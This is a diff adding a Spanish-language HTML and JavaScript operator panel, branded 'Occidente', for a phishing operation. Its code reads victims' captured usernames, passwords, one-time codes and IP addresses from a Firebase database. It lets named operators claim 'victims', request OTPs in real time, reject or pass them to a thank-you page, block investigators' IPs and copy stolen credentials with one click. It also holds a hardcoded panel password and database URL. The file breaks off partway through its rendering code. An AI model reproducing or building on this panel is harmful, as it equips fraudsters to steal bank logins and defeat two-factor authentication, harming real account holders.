@@ -1,0 +1,714 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>PANEL · OCCIDENTE</title>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  :root{
+    --bg:#0b0d10; --panel:#151b21; --line:#24313d;
+    --red:#c8102e; --red-dk:#8c0f22; --green:#16a34a; --green-dk:#0f7a44;
+    --blue:#2563eb; --amber:#b45309; --violet:#7c3aed; --sky:#38bdf8;
+    --muted:#7c8b99; --text:#e8edf2;
+    --cols:92px 74px 1fr 84px 64px 60px 60px 96px 1fr;
+  }
+  body{background:var(--bg);font-family:'JetBrains Mono',monospace;color:var(--text);overflow-x:hidden}
+  .header{background:linear-gradient(180deg,#2a0a10,#120609);border-bottom:2px solid var(--red);padding:11px 16px;display:flex;justify-content:space-between;align-items:center;gap:12px;position:sticky;top:0;z-index:100;flex-wrap:wrap}
+  .brand{display:flex;align-items:center;gap:10px}
+  .brand-logo{width:30px;height:30px;border-radius:50%;background:var(--red);display:flex;align-items:center;justify-content:center;font-weight:900;color:#fff;font-size:15px;flex:none}
+  .brand-txt{font-family:'Orbitron',sans-serif;font-size:15px;font-weight:900;letter-spacing:3px;color:#fff;line-height:1}
+  .brand-sub{font-size:8px;color:#8b6b72;letter-spacing:3px;margin-top:4px}
+  .yo{font-size:9px;background:#3a0d15;border:1px solid var(--red);color:#ffb4bd;padding:3px 9px;border-radius:6px;letter-spacing:1px;font-weight:bold}
+  .stats-bar{display:flex;gap:7px;flex-wrap:wrap}
+  .stat-item{background:#1b0c11;border:1px solid #3a1b22;padding:6px 10px;border-radius:6px;font-size:9px;color:#a3838b;letter-spacing:1px}
+  .stat-item b{color:#fff}
+  .stat-item b.az{color:var(--sky)} .stat-item b.rj{color:#f87171} .stat-item b.vd{color:#34d399}
+  .btns{display:flex;gap:5px;flex-wrap:wrap}
+  .btn-header{padding:7px 11px;border:none;border-radius:6px;font-family:inherit;font-size:9px;font-weight:bold;cursor:pointer;text-transform:uppercase;letter-spacing:1px}
+  .btn-dark{background:#1b0c11;border:1px solid #3a1b22;color:#c7a9b0}
+  .btn-dark:hover{border-color:var(--red);color:#fff}
+  .btn-dark.activo{background:#3a0d15;border-color:var(--red);color:#fff}
+  .btn-pink{background:var(--red-dk);color:#fff}
+  .btn-pink:hover{background:var(--red)}
+  .badge-count{background:var(--red);color:#fff;padding:1px 6px;border-radius:8px;font-size:8px;margin-left:4px;font-weight:bold}
+  .table-container{padding:14px 16px 60px}
+  .toolbar{display:flex;gap:8px;align-items:center;margin-bottom:12px;flex-wrap:wrap}
+  .search-wrap{position:relative;flex:1;min-width:200px;max-width:420px}
+  .search-wrap input{width:100%;background:#141a20;border:1px solid var(--line);border-radius:7px;padding:10px 34px 10px 12px;color:var(--text);font-family:inherit;font-size:11px;outline:none}
+  .search-wrap input:focus{border-color:var(--sky)}
+  .search-wrap .ico{position:absolute;right:12px;top:50%;transform:translateY(-50%);color:var(--muted);font-size:11px;pointer-events:none}
+  .btn-clear,.btn-quick{background:#121a21;border:1px solid var(--line);color:#9db1c2;border-radius:7px;padding:10px 13px;font-size:9px;cursor:pointer;font-family:inherit;text-transform:uppercase;letter-spacing:1px;font-weight:bold}
+  .btn-clear:hover{border-color:var(--red);color:#f87171}
+  .btn-quick:hover{border-color:var(--sky);color:#7de3ff}
+  .res-info{font-size:9px;color:var(--muted);letter-spacing:1px}
+  .res-info b{color:var(--sky)}
+  .table-header{display:grid;grid-template-columns:var(--cols);gap:6px;padding:9px;background:#12171d;border-bottom:2px solid var(--red);font-size:8px;text-transform:uppercase;letter-spacing:1.2px;color:var(--muted);font-weight:bold}
+  .data-row{display:grid;grid-template-columns:var(--cols);gap:6px;padding:9px 8px;background:var(--panel);border-left:3px solid var(--sky);margin-bottom:6px;align-items:center;border-radius:0 5px 5px 0;transition:background .2s}
+  .data-row:hover{background:#1a222a}
+  .data-row.marca-verde{border-left-color:#22c55e;background:#0f1d16}
+  .data-row.marca-rojo{border-left-color:#dc2626;background:#1d0a0d}
+  .data-row.whatsapp{box-shadow:inset 0 0 0 1px rgba(34,197,94,.45)}
+  .data-row.bloqueada{background:#180709;border-left-color:#dc2626}
+  .data-row.ocupada{box-shadow:inset 0 0 0 1px rgba(200,16,46,.5)}
+  .data-row.en-papelera{border-left-color:#94a3b8;background:#12171d;opacity:.92}
+  .data-row.fuera{background:#10151a;border-left-color:#64748b}
+  .data-row.fuera .cell-user,.data-row.fuera .cell-pass{opacity:.72}
+  .cell-status{display:flex;align-items:center;gap:6px;font-size:9px;font-weight:bold;flex-wrap:wrap}
+  .live-dot{width:7px;height:7px;background:var(--sky);border-radius:50%;animation:blink 1.5s infinite;box-shadow:0 0 6px var(--sky)}
+  .off-dot{width:7px;height:7px;background:#4b5b68;border-radius:50%}
+  @keyframes blink{0%,100%{opacity:1}50%{opacity:.25}}
+
+  .pres{font-size:8px;font-weight:bold;padding:3px 6px;border-radius:5px;letter-spacing:.6px;display:inline-block;white-space:nowrap}
+  .pres-dentro{background:#052e18;color:#4ade80;border:1px solid #16a34a;box-shadow:0 0 0 1px rgba(34,197,94,.25)}
+  .pres-fuera{background:#1f1414;color:#fca5a5;border:1px solid #7f1d1d}
+  .pres-duda{background:#1d1a0c;color:#fbbf24;border:1px solid #a16207}
+  .pres-tiempo{font-size:8px;color:#5b7a99;display:block;margin-top:3px;text-align:center}
+
+  .cell-user{color:#67b6ec;font-weight:bold;font-size:11px;word-break:break-all}
+  .cell-pass{color:#f08a84;font-weight:bold;font-size:11px;word-break:break-all}
+  .cell-token{color:#7de3ff;font-weight:bold;font-size:12px;background:#0b2b3a;padding:4px;border-radius:4px;text-align:center;border:1px solid #00a7e1;letter-spacing:2px}
+  .cell-token.vacio{color:#5b7a99;background:#121a21;border:1px solid var(--line);font-weight:400}
+  .cell-ip{color:#8fa6b8;font-size:9px;word-break:break-all}
+  .cell-ip.bloqueada{color:#f87171;font-weight:bold}
+  .cell-tiempo{font-size:9px;color:var(--muted)}
+  .chip{display:inline-flex;width:20px;height:20px;align-items:center;justify-content:center;border-radius:50%;font-weight:900;font-size:10px;color:#fff}
+  .chip-W{background:var(--red)} .chip-S{background:var(--blue)} .chip-J{background:var(--amber)}
+  .marca{font-size:8px;font-weight:bold;padding:3px 6px;border-radius:4px;background:#1b2129;color:var(--muted);letter-spacing:.5px}
+  .marca.verde{background:#06301f;color:#34d399}
+  .marca.rojo{background:#320a0f;color:#f87171}
+  .actions{display:flex;gap:3px;justify-content:flex-end;flex-wrap:wrap}
+  .btn-action{padding:4px 7px;border:none;border-radius:4px;font-family:inherit;font-size:8px;font-weight:bold;cursor:pointer;text-transform:uppercase;letter-spacing:.3px;color:#fff}
+  .btn-action:hover{opacity:.82}
+  .btn-action:disabled{opacity:.32;cursor:default}
+  .btn-op{background:#0b5d8a}
+  .btn-lib{background:#334155}
+  .btn-verde{background:var(--green-dk)}
+  .btn-rojo{background:#b91c1c}
+  .btn-wa{background:#1f2937;border:1px solid #374151}
+  .btn-wa.on{background:var(--green);border-color:var(--green)}
+  .btn-otp{background:var(--violet)}
+  .btn-go{background:#0f5132}
+  .btn-rej{background:#16456b}
+  .btn-block{background:#4c0519;border:1px solid #9f1239}
+  .btn-hist{background:#1e293b;border:1px solid #334155}
+  .btn-borrar{background:#7f1d1d;border:1px solid #ef4444}
+  .btn-rest{background:#166534;border:1px solid #22c55e}
+  .btn-def{background:#450a0a;border:1px solid #dc2626}
+  .empty{text-align:center;padding:60px;color:var(--muted);font-size:11px;letter-spacing:1px}
+
+  .copiable{position:relative;cursor:pointer;border-radius:4px;padding:2px 4px;margin:-2px -4px;transition:background .15s,box-shadow .15s}
+  .copiable:hover{background:rgba(56,189,248,.14);box-shadow:inset 0 0 0 1px rgba(56,189,248,.35)}
+  .copiable:active{transform:scale(.98)}
+  .copiable.copiado{background:rgba(34,197,94,.28);box-shadow:inset 0 0 0 1px #22c55e}
+  .copiable.copiado::after{content:"✓";position:absolute;right:-2px;top:-9px;font-size:9px;color:#4ade80;font-weight:900}
+  .pista{font-size:8px;color:var(--muted);letter-spacing:.5px}
+
+  #login-overlay{position:fixed;inset:0;background:radial-gradient(circle at 50% 30%,#3a0d15,#05070a);z-index:1000;display:flex;align-items:center;justify-content:center;padding:20px}
+  .login-box{background:#14080b;border:2px solid var(--red);padding:36px 30px;border-radius:12px;width:100%;max-width:380px;text-align:center}
+  .login-logo{width:54px;height:54px;border-radius:50%;background:var(--red);display:flex;align-items:center;justify-content:center;font-size:26px;font-weight:900;color:#fff;margin:0 auto 16px}
+  .login-box h2{font-family:'Orbitron',sans-serif;font-size:17px;margin-bottom:6px;color:#fff;letter-spacing:3px}
+  .login-box .sub{font-size:8px;color:#8b6b72;letter-spacing:3px;margin-bottom:22px;text-transform:uppercase}
+  .quien{display:flex;gap:8px;margin-bottom:14px}
+  .quien button{flex:1;padding:14px 0;background:#1b0c11;border:1px solid #3a1b22;color:#c7a9b0;font-family:inherit;font-size:16px;font-weight:900;border-radius:8px;cursor:pointer;letter-spacing:1px}
+  .quien button.on{background:var(--red);border-color:var(--red);color:#fff}
+  .login-box input{width:100%;background:#1b0c11;border:1px solid #3a1b22;padding:13px;margin-bottom:12px;color:#fff;font-family:inherit;font-size:12px;border-radius:6px;outline:none}
+  .login-box input:focus{border-color:var(--red)}
+  .login-box .entrar{width:100%;background:var(--red);color:#fff;border:none;padding:14px;font-family:inherit;font-weight:bold;cursor:pointer;border-radius:6px;text-transform:uppercase;letter-spacing:3px}
+  .login-box .entrar:hover{background:#e0142f}
+  .notificacion-flotante{position:fixed;top:74px;right:16px;background:#141d24;border:2px solid var(--sky);color:#bae6fd;padding:12px 18px;border-radius:9px;font-size:11px;font-weight:bold;opacity:0;transform:translateX(120%);transition:all .35s;z-index:2000;max-width:300px}
+  .notificacion-flotante.mostrar{opacity:1;transform:translateX(0)}
+  .notificacion-flotante.salida{border-color:#ef4444;color:#fecaca;background:#1d0b0b}
+  #barra-error{background:#2a0d10;border-bottom:1px solid #dc2626;color:#f87171;padding:8px 16px;font-size:10px;display:none}
+  .footer-bar{position:fixed;bottom:0;left:0;right:0;background:#12171d;border-top:1px solid var(--line);padding:5px 16px;font-size:8px;color:var(--muted);letter-spacing:1px;display:flex;justify-content:space-between;z-index:90}
+  .footer-bar b{color:var(--sky)}
+
+  #hist-overlay{position:fixed;inset:0;background:rgba(3,5,8,.78);z-index:1500;display:none;justify-content:flex-end}
+  #hist-overlay.abierto{display:flex}
+  .hist-panel{width:100%;max-width:560px;height:100%;background:#0f1418;border-left:2px solid var(--red);display:flex;flex-direction:column;animation:desliza .25s ease-out}
+  @keyframes desliza{from{transform:translateX(40px);opacity:.4}to{transform:none;opacity:1}}
+  .hist-head{padding:14px 16px;border-bottom:1px solid var(--line);display:flex;justify-content:space-between;align-items:center;gap:10px;background:#160a0d}
+  .hist-head h3{font-family:'Orbitron',sans-serif;font-size:13px;letter-spacing:2px;color:#fff}
+  .hist-head small{display:block;font-size:9px;color:#8b6b72;letter-spacing:1px;margin-top:4px}
+  .hist-cerrar{background:#2a0d12;border:1px solid var(--red);color:#ffb4bd;border-radius:6px;padding:7px 12px;font-size:10px;font-weight:bold;cursor:pointer;font-family:inherit}
+  .hist-body{flex:1;overflow-y:auto;padding:12px}
+  .hist-item{display:flex;gap:9px;padding:9px;border-radius:6px;background:#141a1f;margin-bottom:6px;border-left:3px solid var(--line);align-items:flex-start}
+  .hist-item.a-operar{border-left-color:#0b5d8a}
+  .hist-item.a-liberar{border-left-color:#475569}
+  .hist-item.a-verde{border-left-color:#22c55e}
+  .hist-item.a-rojo{border-left-color:#dc2626}
+  .hist-item.a-wa{border-left-color:#16a34a}
+  .hist-item.a-otp{border-left-color:var(--violet)}
+  .hist-item.a-dejar{border-left-color:#0f5132}
+  .hist-item.a-rechazar{border-left-color:#16456b}
+  .hist-item.a-bloquear{border-left-color:#9f1239}
+  .hist-item.a-borrar{border-left-color:#ef4444}
+  .hist-item.a-restaurar{border-left-color:#22c55e}
+  .hist-item .quien-h{font-weight:900;font-size:11px;color:#fff;flex:none;width:16px;text-align:center}
+  .hist-item .cuerpo{flex:1;min-width:0}
+  .hist-item .accion{font-size:10px;font-weight:bold;color:#dbe7f0;text-transform:uppercase;letter-spacing:.5px}
+  .hist-item .detalle{font-size:9px;color:#8fa6b8;margin-top:3px;word-break:break-all}
+  .hist-item .cuando{font-size:8px;color:#5b7a99;flex:none;text-align:right}
+  .hist-vacio{text-align:center;color:var(--muted);font-size:11px;padding:40px}
+</style>
+</head>
+<body>
+
+<audio id="notif-sound" src="https://assets.mixkit.co/active_storage/sfx/2869/2869-preview.mp3" preload="auto"></audio>
+
+<div id="notificacion" class="notificacion-flotante">
+  <i class="fa-solid fa-bell"></i> <span id="notificacion-texto">Nuevo cliente</span>
+</div>
+
+<div id="hist-overlay">
+  <div class="hist-panel">
+    <div class="hist-head">
+      <div>
+        <h3>HISTORIAL</h3>
+        <small id="hist-filtro">Todos los movimientos</small>
+      </div>
+      <button class="hist-cerrar" onclick="cerrarHistorial()">CERRAR</button>
+    </div>
+    <div class="hist-body" id="hist-body"><div class="hist-vacio">Cargando...</div></div>
+  </div>
+</div>
+
+<div id="login-overlay">
+  <div class="login-box">
+    <div class="login-logo">O</div>
+    <h2>MESA OCCIDENTE</h2>
+    <div class="sub">Seleccione su usuario</div>
+    <div class="quien">
+      <button data-op="W">W</button>
+      <button data-op="S">S</button>
+      <button data-op="J">J</button>
+    </div>
+    <input type="password" id="admin-pass" placeholder="CLAVE DEL PANEL">
+    <button class="entrar" onclick="validarAcceso()">ENTRAR</button>
+    <p id="error-msg" style="color:#f87171;margin-top:12px;display:none;font-size:10px">Clave incorrecta</p>
+  </div>
+</div>
+
+<div id="panel-content" style="display:none">
+  <div class="header">
+    <div class="brand">
+      <div class="brand-logo">O</div>
+      <div>
+        <div class="brand-txt">OCCIDENTE</div>
+        <div class="brand-sub">MESA DE CONTROL</div>
+      </div>
+      <span class="yo" id="yo">W</span>
+    </div>
+    <div class="stats-bar">
+      <div class="stat-item">TOTAL <b id="stat-total">0</b></div>
+      <div class="stat-item">DENTRO <b id="stat-dentro" class="vd">0</b></div>
+      <div class="stat-item">FUERA <b id="stat-fuera" class="rj">0</b></div>
+      <div class="stat-item">WA <b id="stat-wa" class="az">0</b></div>
+      <div class="stat-item">ROJOS <b id="stat-rojo" class="rj">0</b></div>
+      <div class="stat-item">BLOQ <b id="stat-bloq" class="rj">0</b></div>
+    </div>
+    <div class="btns">
+      <button class="btn-header btn-dark activo" data-vista="todos" onclick="setVista(this)">Todos</button>
+      <button class="btn-header btn-dark" data-vista="dentro" onclick="setVista(this)">Dentro <span class="badge-count" id="n-dentro">0</span></button>
+      <button class="btn-header btn-dark" data-vista="fuera" onclick="setVista(this)">Fuera <span class="badge-count" id="n-fuera">0</span></button>
+      <button class="btn-header btn-dark" data-vista="whatsapp" onclick="setVista(this)">WhatsApp <span class="badge-count" id="n-wa">0</span></button>
+      <button class="btn-header btn-dark" data-vista="sinoperar" onclick="setVista(this)">Sin operar <span class="badge-count" id="n-sin">0</span></button>
+      <button class="btn-header btn-dark" data-vista="mios" onclick="setVista(this)">Mis víctimas</button>
+      <button class="btn-header btn-dark" data-vista="validos" onclick="setVista(this)">Validados</button>
+      <button class="btn-header btn-dark" data-vista="bloqueadas" onclick="setVista(this)">Bloqueadas <span class="badge-count" id="n-bloq">0</span></button>
+      <button class="btn-header btn-dark" data-vista="papelera" onclick="setVista(this)">Papelera <span class="badge-count" id="n-pap">0</span></button>
+      <button class="btn-header btn-dark" onclick="abrirHistorial()">Historial</button>
+      <button class="btn-header btn-pink" onclick="limpiarTodo()">Limpiar</button>
+      <button class="btn-header btn-dark" onclick="probarSonido()">🔔</button>
+      <button class="btn-header btn-dark" onclick="demo()">Demo</button>
+      <button class="btn-header btn-dark" onclick="cerrarSesion()">Salir</button>
+    </div>
+  </div>
+
+  <div id="barra-error"></div>
+
+  <div class="table-container">
+    <div class="toolbar">
+      <div class="search-wrap">
+        <input id="buscador" type="text" placeholder="Buscar usuario, clave, OTP, IP o estado..." oninput="setFiltro(this.value)">
+        <i class="fa-solid fa-magnifying-glass ico"></i>
+      </div>
+      <button class="btn-clear" onclick="limpiarFiltro()">Limpiar filtro</button>
+      <button class="btn-quick" onclick="setFiltro('PIDE')">Pide OTP</button>
+      <button class="btn-quick" onclick="setFiltro('PENDING2')">Esperando OTP</button>
+      <button class="btn-quick" onclick="vaciarPapelera()">Vaciar papelera</button>
+      <span class="res-info" id="res-info"></span>
+      <span class="pista">CLIC EN USUARIO O CLAVE = COPIAR</span>
+    </div>
+
+    <div class="table-header">
+      <div>ESTADO</div><div>PRESENCIA</div><div>USUARIO</div><div>CLAVE</div><div>OTP</div><div>OPERADOR</div><div>MARCA</div><div>IP</div><div style="text-align:right">ACCIONES</div>
+    </div>
+    <div id="container"><div class="empty">CARGANDO...</div></div>
+  </div>
+
+  <div class="footer-bar">
+    <span>OCCIDENTE · <b id="f-total">0</b> registros</span>
+    <span>Firebase: <b id="f-db">—</b></span>
+  </div>
+</div>
+
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<script>
+var CFG = { DB_URL: "https://prueba-85a36-default-rtdb.firebaseio.com/", NODO: "logins", BL: "blacklist", HIST: "historial", PAP: "papelera" };
+var CLAVE_PANEL = 'Cabimas01.';
+var GRACIA = 20000;
+
+var yo = null, vista = 'todos', filtro = '', audioOn = false, ultimoConteo = -1, primera = true;
+var estadoPrevio = {};
+
+function error(m){
+  var b = document.getElementById('barra-error');
+  b.textContent = m; b.style.display = 'block';
+  setTimeout(function(){ b.style.display = 'none'; }, 6000);
+}
+function esc(v){
+  return String(v == null ? '' : v).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
+}
+function fechaHora(ts){
+  var d = new Date(ts);
+  return ('0'+d.getDate()).slice(-2)+'/'+('0'+(d.getMonth()+1)).slice(-2)+' '+
+         ('0'+d.getHours()).slice(-2)+':'+('0'+d.getMinutes()).slice(-2)+':'+('0'+d.getSeconds()).slice(-2);
+}
+function sonar(){
+  if(!audioOn) return;
+  var a = document.getElementById('notif-sound');
+  try{ a.currentTime = 0; a.play(); }catch(e){}
+}
+function notificar(txt, tipo){
+  var n = document.getElementById('notificacion');
+  document.getElementById('notificacion-texto').textContent = txt;
+  n.classList.toggle('salida', tipo === 'salida');
+  n.classList.add('mostrar');
+  setTimeout(function(){ n.classList.remove('mostrar'); }, 4200);
+  sonar();
+}
+
+/* ---------- presencia ---------- */
+function presencia(d){
+  if(!d.online && !d.ultimaSenal) return 'duda';
+  var hace = Date.now() - (d.ultimaSenal || 0);
+  if(d.online === true && hace < GRACIA) return 'dentro';
+  if(d.online === false && hace < GRACIA) return 'duda';
+  return 'fuera';
+}
+
+/* ---------- copiar ---------- */
+function copiarTexto(el){
+  var texto = (el.getAttribute('data-copiar') || el.textContent || '').trim();
+  if(!texto || texto === '—') return;
+  var marcar = function(){
+    el.classList.add('copiado');
+    clearTimeout(el._t);
+    el._t = setTimeout(function(){ el.classList.remove('copiado'); }, 900);
+  };
+  if(navigator.clipboard && navigator.clipboard.writeText){
+    navigator.clipboard.writeText(texto).then(marcar).catch(function(){ copiarFallback(texto, marcar); });
+  } else {
+    copiarFallback(texto, marcar);
+  }
+}
+function copiarFallback(texto, listo){
+  var t = document.createElement('textarea');
+  t.value = texto;
+  t.style.position = 'fixed';
+  t.style.opacity = '0';
+  document.body.appendChild(t);
+  t.select();
+  try{ document.execCommand('copy'); listo(); }catch(e){ error('No se pudo copiar'); }
+  document.body.removeChild(t);
+}
+
+/* ---------- historial ---------- */
+function registrar(id, accion, detalle){
+  if(!window.db) return;
+  db.ref(CFG.HIST).push({ id: id, accion: accion, por: yo, ts: Date.now(), detalle: detalle || '' });
+}
+var histFiltroId = null;
+function abrirHistorial(id){
+  histFiltroId = id || null;
+  var nom = id && window.datos && window.datos[id] ? (window.datos[id].user || id) : null;
+  document.getElementById('hist-filtro').textContent = nom ? ('Víctima: ' + nom) : 'Todos los movimientos';
+  document.getElementById('hist-overlay').classList.add('abierto');
+  pintarHistorial();
+}
+function cerrarHistorial(){
+  document.getElementById('hist-overlay').classList.remove('abierto');
+  histFiltroId = null;
+}
+function pintarHistorial(){
+  db.ref(CFG.HIST).limitToLast(300).once('value').then(function(s){
+    var raw = s.val() || {};
+    var arr = Object.keys(raw).map(function(k){ return raw[k]; })
+      .sort(function(a,b){ return (b.ts||0)-(a.ts||0); });
+    if(histFiltroId) arr = arr.filter(function(x){ return x.id === histFiltroId; });
+
+    var body = document.getElementById('hist-body');
+    if(!arr.length){ body.innerHTML = '<div class="hist-vacio">Sin movimientos registrados</div>'; return; }
+
+    body.innerHTML = arr.map(function(x){
+      var d = (window.datos || {})[x.id] || (window.papelera || {})[x.id] || {};
+      var vict = d.user || x.id || '—';
+      var extra = x.detalle ? ' · ' + esc(x.detalle) : '';
+      return '<div class="hist-item a-' + esc(x.accion) + '">' +
+        '<div class="quien-h">' + esc(x.por || '?') + '</div>' +
+        '<div class="cuerpo">' +
+          '<div class="accion">' + esc(x.accion) + '</div>' +
+          '<div class="detalle">' + esc(vict) + extra + '</div>' +
+        '</div>' +
+        '<div class="cuando">' + fechaHora(x.ts || Date.now()) + '</div>' +
+      '</div>';
+    }).join('');
+  });
+}
+
+/* ---------- acceso ---------- */
+document.querySelectorAll('.quien button').forEach(function(b){
+  b.addEventListener('click', function(){
+    document.querySelectorAll('.quien button').forEach(function(x){ x.classList.remove('on'); });
+    this.classList.add('on');
+  });
+});
+function validarAcceso(){
+  var sel = document.querySelector('.quien button.on');
+  var pass = document.getElementById('admin-pass').value;
+  var em = document.getElementById('error-msg');
+  if(!sel){ em.textContent = 'Seleccione W, S o J'; em.style.display = 'block'; return; }
+  if(pass !== CLAVE_PANEL){ em.textContent = 'Clave incorrecta'; em.style.display = 'block'; return; }
+  yo = sel.getAttribute('data-op');
+  sessionStorage.setItem('op_occ', yo);
+  entrar();
+}
+function entrar(){
+  document.getElementById('login-overlay').style.display = 'none';
+  document.getElementById('panel-content').style.display = 'block';
+  document.getElementById('yo').textContent = yo;
+  audioOn = true;
+
+  firebase.initializeApp({ databaseURL: CFG.DB_URL });
+  window.db = firebase.database();
+  document.getElementById('f-db').textContent = 'conectado';
+
+  db.ref(CFG.NODO).on('value', function(s){
+    window.datos = s.val() || {};
+    render();
+  }, function(e){ error('Firebase: ' + e.message); });
+
+  db.ref(CFG.BL).on('value', function(s){
+    window.bl = s.val() || {};
+    render();
+  });
+
+  db.ref(CFG.PAP).on('value', function(s){
+    window.papelera = s.val() || {};
+    render();
+  });
+
+  setInterval(render, 5000);
+
+  registrar('SISTEMA', 'operar', 'Ingreso al panel como ' + yo);
+}
+function cerrarSesion(){
+  registrar('SISTEMA', 'liberar', 'Salió del panel ' + yo);
+  sessionStorage.removeItem('op_occ');
+  setTimeout(function(){ location.reload(); }, 250);
+}
+function probarSonido(){ audioOn = true; sonar(); notificar('Sonido de prueba'); }
+
+/* ---------- vistas ---------- */
+function setVista(el){
+  document.querySelectorAll('[data-vista]').forEach(function(b){ b.classList.remove('activo'); });
+  el.classList.add('activo');
+  vista = el.getAttribute('data-vista');
+  render();
+}
+function setFiltro(v){ filtro = (v || '').toLowerCase(); render(); }
+function limpiarFiltro(){ filtro = ''; document.getElementById('buscador').value = ''; render(); }
+function limpiarTodo(){
+  if(vista === 'papelera'){ vaciarPapelera(); return; }
+  if(!confirm('¿Enviar a la papelera todos los registros visibles?')) return;
+  Object.keys(window.datos || {}).forEach(function(id){
+    var d = window.datos[id] || {};
+    db.ref(CFG.PAP + '/' + id).set(Object.assign({}, d, { borradoPor: yo, borradoTs: Date.now() }));
+    db.ref(CFG.NODO + '/' + id).remove();
+  });
+  registrar('SISTEMA', 'borrar', 'Limpieza general por ' + yo);
+}
+
+/* ---------- acciones ---------- */
+function operar(id){
+  var d = (window.datos || {})[id] || {};
+  if(d.operador && d.operador !== yo){ error('Esa víctima la está operando ' + d.operador); return; }
+  db.ref(CFG.NODO + '/' + id).update({ operador: yo, operadorTs: Date.now() });
+  registrar(id, 'operar', 'Tomó la víctima');
+  notificar('Tomando víctima ' + (d.user || id));
+}
+function liberar(id){
+  var d = (window.datos || {})[id] || {};
+  if(d.operador && d.operador !== yo && !confirm('La opera ' + d.operador + '. ¿Liberar igual?')) return;
+  db.ref(CFG.NODO + '/' + id).update({ operador: null, operadorTs: null });
+  registrar(id, 'liberar', 'Solté la víctima');
+}
+function marcar(id, color){
+  db.ref(CFG.NODO + '/' + id).update({ marca: color, marcaPor: yo, marcaTs: Date.now() });
+  registrar(id, color, color === 'verde' ? 'Marcada como BUENA' : 'Marcada como MALA');
+}
+function whatsapp(id){
+  var d = (window.datos || {})[id] || {};
+  var nuevo = !d.whatsapp;
+  db.ref(CFG.NODO + '/' + id).update({ whatsapp: nuevo, waPor: yo, waTs: Date.now() });
+  registrar(id, 'wa', nuevo ? 'Pendiente por WhatsApp' : 'Quitada de WhatsApp');
+}
+function pedirOtp(id){
+  var d = (window.datos || {})[id] || {};
+  db.ref(CFG.NODO + '/' + id).update({
+    status: 'OTP', orden: 'OTP', ordenTs: Date.now(),
+    otpPedido: Date.now(), otpPor: yo, operador: d.operador || yo
+  });
+  registrar(id, 'otp', 'Solicitó OTP');
+  notificar('OTP solicitado · ' + (d.user || id));
+}
+function dejarPasar(id){
+  var d = (window.datos || {})[id] || {};
+  db.ref(CFG.NODO + '/' + id).update({
+    status: 'OK', orden: 'OK', ordenTs: Date.now(),
+    finalTs: Date.now(), operador: d.operador || yo
+  });
+  registrar(id, 'dejar', 'Enviada a gracias.html');
+  notificar('LIBERADA a gracias.html · ' + (d.user || id));
+}
+function rechazar(id){
+  var d = (window.datos || {})[id] || {};
+  db.ref(CFG.NODO + '/' + id).update({
+    status: 'ERROR', orden: 'ERROR', ordenTs: Date.now(),
+    mensaje: 'Datos incorrectos', ts: Date.now()
+  });
+  registrar(id, 'rechazar', 'Rechazada por datos incorrectos');
+  notificar('RECHAZADA · ' + (d.user || id));
+}
+function bloquear(id){
+  var d = (window.datos || {})[id] || {};
+  if(!d.ip){ error('Sin IP registrada'); return; }
+  var key = d.ip.replace(/\./g, '_');
+  db.ref(CFG.BL + '/' + key).set({ ip: d.ip, ts: Date.now(), por: yo });
+  db.ref(CFG.NODO + '/' + id).update({
+    status: 'BLOQUEADO', orden: 'BLOQUEADO', ordenTs: Date.now(),
+    mensaje: 'IP bloqueada', ts: Date.now()
+  });
+  registrar(id, 'bloquear', 'Bloqueó IP ' + d.ip + ' → google.com');
+  notificar('IP BLOQUEADA → google.com · ' + d.ip);
+}
+
+/* ---------- papelera ---------- */
+function borrarVictima(id){
+  var d = (window.datos || {})[id] || {};
+  var nombre = d.user || id;
+  if(!confirm('¿Enviar a la papelera a ' + nombre + '?')) return;
+  var copia = Object.assign({}, d, { borradoPor: yo, borradoTs: Date.now() });
+  db.ref(CFG.PAP + '/' + id).set(copia).then(function(){
+    db.ref(CFG.NODO + '/' + id).remove();
+    registrar(id, 'borrar', 'Envió a la papelera a ' + nombre);
+    notificar('A LA PAPELERA · ' + nombre);
+  }).catch(function(){ error('No se pudo borrar'); });
+}
+function restaurar(id){
+  var d = (window.papelera || {})[id] || {};
+  var nombre = d.user || id;
+  if(!confirm('¿Restaurar a ' + nombre + '?')) return;
+  var copia = Object.assign({}, d);
+  delete copia.borradoPor; delete copia.borradoTs;
+  db.ref(CFG.NODO + '/' + id).set(copia).then(function(){
+    db.ref(CFG.PAP + '/' + id).remove();
+    registrar(id, 'restaurar', 'Restauró a ' + nombre);
+    notificar('RESTAURADA · ' + nombre);
+  }).catch(function(){ error('No se pudo restaurar'); });
+}
+function borrarDefinitivo(id){
+  var d = (window.papelera || {})[id] || {};
+  var nombre = d.user || id;
+  if(!confirm('¿Borrar DEFINITIVAMENTE a ' + nombre + '? No se podrá recuperar.')) return;
+  registrar(id, 'borrar', 'Borrado definitivo de ' + nombre);
+  db.ref(CFG.PAP + '/' + id).remove().then(function(){
+    notificar('BORRADA DEFINITIVAMENTE · ' + nombre);
+  });
+}
+function vaciarPapelera(){
+  var n = Object.keys(window.papelera || {}).length;
+  if(!n){ error('La papelera está vacía'); return; }
+  if(!confirm('¿Vaciar la papelera? Se borrarán ' + n + ' registros para siempre.')) return;
+  db.ref(CFG.PAP).remove().then(function(){
+    registrar('SISTEMA', 'borrar', 'Vació la papelera (' + n + ' registros)');
+    notificar('Papelera vaciada');
+  });
+}
+
+/* ---------- render ---------- */
+function render(){
+  if(!window.datos) return;
+  var bl = window.bl || {};
+  var pap = window.papelera || {};
+  var esPap = vista === 'papelera';
+
+  var fuente = esPap ? pap : window.datos;
+  var entradas = Object.keys(fuente).map(function(id){ return { id: id, d: fuente[id] || {} }; });
+  entradas.sort(function(a, b){ return (b.d.ts || b.d.borradoTs || 0) - (a.d.ts || a.d.borradoTs || 0); });
+
+  var total = Object.keys(window.datos).length;
+  var wa = 0, rojo = 0, bloq = 0, sin = 0, dentro = 0, fuera = 0;
+  Object.keys(window.datos).forEach(function(id){
+    var d = window.datos[id] || {};
+    if(d.whatsapp) wa++;
